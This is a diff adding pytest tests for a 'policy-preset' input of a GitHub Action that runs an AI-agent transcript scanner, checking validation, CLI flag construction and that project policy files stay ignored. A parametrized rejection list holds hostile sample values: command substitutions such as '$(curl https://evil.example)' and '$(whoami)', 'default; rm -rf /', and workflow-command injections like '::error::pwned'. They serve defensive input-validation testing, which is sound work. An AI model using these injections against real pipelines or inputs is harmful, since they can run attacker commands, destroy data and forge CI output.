@@ -78,6 +78,7 @@ def test_input_defaults() -> None:
     assert inputs.fail_on == "high"
     assert inputs.strict_coverage is False
     assert inputs.config == ""
+    assert inputs.policy_preset == ""
 
 
 def test_input_paths_are_one_per_line_and_keep_spaces() -> None:
@@ -99,6 +100,43 @@ def test_input_paths_are_one_per_line_and_keep_spaces() -> None:
 def test_input_validation(env: dict[str, str], message: str) -> None:
     with pytest.raises(action.InputError, match=message):
         action.parse_inputs(env)
+
+
+@pytest.mark.parametrize("preset", ["default", "relaxed", "strict"])
+def test_input_policy_preset_accepts_known_values(preset: str) -> None:
+    inputs = action.parse_inputs({"INPUT_POLICY_PRESET": preset})
+    assert inputs.policy_preset == preset
+
+
+def test_input_policy_preset_normalizes_case_and_whitespace() -> None:
+    inputs = action.parse_inputs({"INPUT_POLICY_PRESET": "  RELAXED  "})
+    assert inputs.policy_preset == "relaxed"
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        "unknown",
+        "STRICTER",
+        "default\n::error::pwned",
+        "relaxed\r\n##[error]bad",
+        "$(curl https://evil.example)",
+        "`id`",
+        "default; rm -rf /",
+        "strict && echo pwned",
+        "::set-output name=x::y",
+        "default%0A::warning::bad",
+    ],
+)
+def test_input_policy_preset_rejects_hostile_or_unknown(value: str) -> None:
+    with pytest.raises(action.InputError) as exc_info:
+        action.parse_inputs({"INPUT_POLICY_PRESET": value})
+    message = str(exc_info.value)
+    assert message == "policy-preset must be one of default, relaxed, strict"
+    # The untrusted value must never appear in the error message.
+    assert value not in message
+    for fragment in ("::error", "::warning", "##[", "\n", "\r"):
+        assert fragment not in message
 
 
 # --- changed sessions -------------------------------------------------------
@@ -221,6 +259,7 @@ def test_scan_command_defaults_to_no_config() -> None:
         "--",
         "a.jsonl",
     ]
+    assert not any(arg.startswith("--policy-preset") for arg in command)
 
 
 def test_scan_command_optional_flags() -> None:
@@ -238,6 +277,24 @@ def test_scan_command_optional_flags() -> None:
     assert command[command.index("--min-severity") + 1] == "medium"
     assert "--strict-coverage" in command
     assert command[command.index("--fail-on") + 1] == "critical"
+
+
+def test_scan_command_includes_policy_preset() -> None:
+    command = action.scan_command(["a.jsonl"], action.Inputs(policy_preset="relaxed"))
+    assert "--policy-preset=relaxed" in command
+    # The preset must not weaken the changed-policy guard.
+    assert "--no-config" in command
+    assert "--config=" not in " ".join(command)
+
+
+def test_scan_command_policy_preset_with_config_keeps_cli_precedence_shape() -> None:
+    command = action.scan_command(
+        ["a.jsonl"], action.Inputs(policy_preset="strict", config="policy.toml")
+    )
+    assert "--policy-preset=strict" in command
+    assert "--config=policy.toml" in command
+    # Explicit config is a single source; no discovered-config guard needed/used.
+    assert "--no-config" not in command
 
 
 def test_parse_counts_keeps_only_aggregates() -> None:
@@ -454,6 +511,36 @@ def test_bad_input_after_success_appends_safe_failure(tmp_path: Path, monkeypatc
     assert "| Coverage | incomplete |" in current
     assert "| Sessions | 0 |" in current
     assert "private-marker" not in current + output.read_text() + err.getvalue()
+
+
+def test_main_rejects_bad_policy_preset_without_injection(tmp_path: Path) -> None:
+    output = tmp_path / "output"
+    summary = tmp_path / "summary"
+    err = io.StringIO()
+    bad = "strict\n::error::pwned$(whoami)"
+    code = action.main(
+        env={
+            "INPUT_PATH": "sessions/a.jsonl",
+            "INPUT_POLICY_PRESET": bad,
+            "GITHUB_OUTPUT": str(output),
+            "GITHUB_STEP_SUMMARY": str(summary),
+        },
+        run=lambda *args, **kwargs: pytest.fail("must not run"),
+        out=io.StringIO(),
+        err=err,
+    )
+    assert code == action.EXIT_ERROR
+    assert err.getvalue() == "agent-soc action: policy-preset must be one of default, relaxed, strict\n"
+    values = outputs(output)
+    assert values == action.output_values(action.empty_counts(), action.EXIT_ERROR)
+    assert values["exit-code"] == "1"
+    assert values["findings"] == "0"
+    summary_text = summary.read_text()
+    assert "Failed" in summary_text
+    assert "(exit 1)" in summary_text
+    assert "pwned" not in summary_text
+    assert "::error::" not in summary_text
+    assert "$(whoami)" not in summary_text
 
 
 def test_main_publishes_when_changed_session_discovery_fails(tmp_path: Path) -> None:
@@ -919,6 +1006,7 @@ def test_action_metadata() -> None:
         "min-severity",
         "workspace",
         "config",
+        "policy-preset",
         "baseline",
         "strict-coverage",
         "python-version",
@@ -926,6 +1014,7 @@ def test_action_metadata() -> None:
     assert inputs["path"]["default"] == ""
     assert inputs["changed"]["default"] == "true"
     assert inputs["fail-on"]["default"] == "high"
+    assert inputs["policy-preset"]["default"] == ""
     assert inputs["baseline"]["default"] == ""
     assert inputs["strict-coverage"]["default"] == "false"
 
@@ -1601,3 +1690,254 @@ def test_main_baseline_suppressed_invalid_values(tmp_path: Path, monkeypatch) ->
         assert code == action.EXIT_OK
         assert "| Baseline | applied |" in summary.read_text()
         assert "suppressed" not in summary.read_text()
+
+
+# --- policy preset ----------------------------------------------------------
+
+
+@pytest.mark.parametrize("preset", ["default", "relaxed", "strict"])
+def test_policy_preset_matches_cli(tmp_path: Path, monkeypatch: pytest.MonkeyPatch, preset: str) -> None:
+    monkeypatch.setenv("PYTHONPATH", str(ROOT / "src"))
+    transcript = tmp_path / "session.jsonl"
+    transcript.write_bytes((FIXTURES / "claude_code_suspicious.jsonl").read_bytes())
+    output = tmp_path / "output"
+    summary = tmp_path / "summary"
+
+    cli = run_cli(
+        [
+            "agent-soc",
+            "scan",
+            "--summary",
+            "--no-config",
+            f"--policy-preset={preset}",
+            "--fail-on",
+            "high",
+            "--",
+            str(transcript),
+        ],
+        cwd=tmp_path,
+        capture_output=True,
+        text=True,
+    )
+    assert cli.stdout.strip(), cli.stderr
+    counts = json.loads(cli.stdout)
+
+    env = {
+        "GITHUB_WORKSPACE": str(tmp_path),
+        "INPUT_PATH": str(transcript),
+        "INPUT_POLICY_PRESET": preset,
+        "INPUT_FAIL_ON": "high",
+        "GITHUB_OUTPUT": str(output),
+        "GITHUB_STEP_SUMMARY": str(summary),
+    }
+    code = action.main(env=env, run=run_cli, out=io.StringIO(), err=io.StringIO())
+
+    assert code == cli.returncode
+    values = outputs(output)
+    assert int(values["sessions"]) == counts["sessions"]
+    assert int(values["tool-calls"]) == counts["tool_calls"]
+    assert int(values["findings"]) == counts["findings"]
+    assert json.loads(values["by-severity"]) == counts["by_severity"]
+    assert values["coverage"] == ("incomplete" if counts["incomplete"] else "complete")
+    assert values["exit-code"] == str(cli.returncode)
+
+
+def test_empty_policy_preset_keeps_default_behavior(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("PYTHONPATH", str(ROOT / "src"))
+    transcript = tmp_path / "session.jsonl"
+    transcript.write_bytes((FIXTURES / "claude_code_suspicious.jsonl").read_bytes())
+    output = tmp_path / "output"
+
+    cli = run_cli(
+        [
+            "agent-soc",
+            "scan",
+            "--summary",
+            "--no-config",
+            "--fail-on",
+            "high",
+            "--",
+            str(transcript),
+        ],
+        cwd=tmp_path,
+        capture_output=True,
+        text=True,
+    )
+    counts = json.loads(cli.stdout)
+
+    env = {
+        "GITHUB_WORKSPACE": str(tmp_path),
+        "INPUT_PATH": str(transcript),
+        "INPUT_POLICY_PRESET": "",
+        "INPUT_FAIL_ON": "high",
+        "GITHUB_OUTPUT": str(output),
+        "GITHUB_STEP_SUMMARY": str(tmp_path / "summary"),
+    }
+    code = action.main(env=env, run=run_cli, out=io.StringIO(), err=io.StringIO())
+    assert code == cli.returncode
+    values = outputs(output)
+    assert int(values["findings"]) == counts["findings"]
+    assert json.loads(values["by-severity"]) == counts["by_severity"]
+    assert values["exit-code"] == str(cli.returncode)
+
+
+def test_policy_preset_with_config_matches_cli_precedence(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("PYTHONPATH", str(ROOT / "src"))
+    transcript = tmp_path / "session.jsonl"
+    transcript.write_bytes((FIXTURES / "claude_code_suspicious.jsonl").read_bytes())
+    config = tmp_path / "policy.toml"
+    config.write_text(
+        'disable_rules = []\nmin_severity = "low"\n',
+        encoding="utf-8",
+    )
+    output = tmp_path / "output"
+
+    cli = run_cli(
+        [
+            "agent-soc",
+            "scan",
+            "--summary",
+            "--policy-preset=relaxed",
+            f"--config={config}",
+            "--fail-on",
+            "high",
+            "--",
+            str(transcript),
+        ],
+        cwd=tmp_path,
+        capture_output=True,
+        text=True,
+    )
+    counts = json.loads(cli.stdout)
+
+    env = {
+        "GITHUB_WORKSPACE": str(tmp_path),
+        "INPUT_PATH": str(transcript),
+        "INPUT_POLICY_PRESET": "relaxed",
+        "INPUT_CONFIG": str(config),
+        "INPUT_FAIL_ON": "high",
+        "GITHUB_OUTPUT": str(output),
+        "GITHUB_STEP_SUMMARY": str(tmp_path / "summary"),
+    }
+    code = action.main(env=env, run=run_cli, out=io.StringIO(), err=io.StringIO())
+    assert code == cli.returncode
+    values = outputs(output)
+    assert int(values["findings"]) == counts["findings"] == 16
+    assert json.loads(values["by-severity"]) == counts["by_severity"]
+
+    relaxed_only = run_cli(
+        [
+            "agent-soc",
+            "scan",
+            "--summary",
+            "--no-config",
+            "--policy-preset=relaxed",
+            "--fail-on",
+            "high",
+            "--",
+            str(transcript),
+        ],
+        cwd=tmp_path,
+        capture_output=True,
+        text=True,
+    )
+    assert json.loads(relaxed_only.stdout)["findings"] == 14
+
+
+def test_project_policy_file_stays_ignored_when_preset_set(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("PYTHONPATH", str(ROOT / "src"))
+    transcript = tmp_path / "session.jsonl"
+    transcript.write_bytes((FIXTURES / "claude_code_suspicious.jsonl").read_bytes())
+    # This project policy would hide findings if it were discovered.
+    (tmp_path / ".agent-soc.toml").write_text(
+        'min_severity = "medium"\ndisable_rules = ["OUTBOUND_NETWORK"]\n',
+        encoding="utf-8",
+    )
+    output = tmp_path / "output"
+
+    cli = run_cli(
+        [
+            "agent-soc",
+            "scan",
+            "--summary",
+            "--no-config",
+            "--policy-preset=default",
+            "--fail-on",
+            "high",
+            "--",
+            str(transcript),
+        ],
+        cwd=tmp_path,
+        capture_output=True,
+        text=True,
+    )
+    counts = json.loads(cli.stdout)
+
+    env = {
+        "GITHUB_WORKSPACE": str(tmp_path),
+        "INPUT_PATH": str(transcript),
+        "INPUT_POLICY_PRESET": "default",
+        "INPUT_FAIL_ON": "high",
+        "GITHUB_OUTPUT": str(output),
+        "GITHUB_STEP_SUMMARY": str(tmp_path / "summary"),
+    }
+    code = action.main(env=env, run=run_cli, out=io.StringIO(), err=io.StringIO())
+    assert code == cli.returncode
+    values = outputs(output)
+    assert int(values["findings"]) == counts["findings"] == 16
+    assert json.loads(values["by-severity"]) == counts["by_severity"]
+
+
+def test_project_policy_file_stays_ignored_when_preset_and_config_set(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("PYTHONPATH", str(ROOT / "src"))
+    transcript = tmp_path / "session.jsonl"
+    transcript.write_bytes((FIXTURES / "claude_code_suspicious.jsonl").read_bytes())
+    # A hostile project policy that must not be discovered.
+    (tmp_path / ".agent-soc.toml").write_text(
+        'min_severity = "critical"\n',
+        encoding="utf-8",
+    )
+    explicit = tmp_path / "reviewed.toml"
+    explicit.write_text('min_severity = "low"\n', encoding="utf-8")
+    output = tmp_path / "output"
+
+    cli = run_cli(
+        [
+            "agent-soc",
+            "scan",
+            "--summary",
+            "--policy-preset=relaxed",
+            f"--config={explicit}",
+            "--fail-on",
+            "high",
+            "--",
+            str(transcript),
+        ],
+        cwd=tmp_path,
+        capture_output=True,
+        text=True,
+    )
+    counts = json.loads(cli.stdout)
+
+    env = {
+        "GITHUB_WORKSPACE": str(tmp_path),
+        "INPUT_PATH": str(transcript),
+        "INPUT_POLICY_PRESET": "relaxed",
+        "INPUT_CONFIG": str(explicit),
+        "INPUT_FAIL_ON": "high",
+        "GITHUB_OUTPUT": str(output),
+        "GITHUB_STEP_SUMMARY": str(tmp_path / "summary"),
+    }
+    code = action.main(env=env, run=run_cli, out=io.StringIO(), err=io.StringIO())
+    assert code == cli.returncode
+    values = outputs(output)
+    assert int(values["findings"]) == counts["findings"]
+    assert json.loads(values["by-severity"]) == counts["by_severity"]
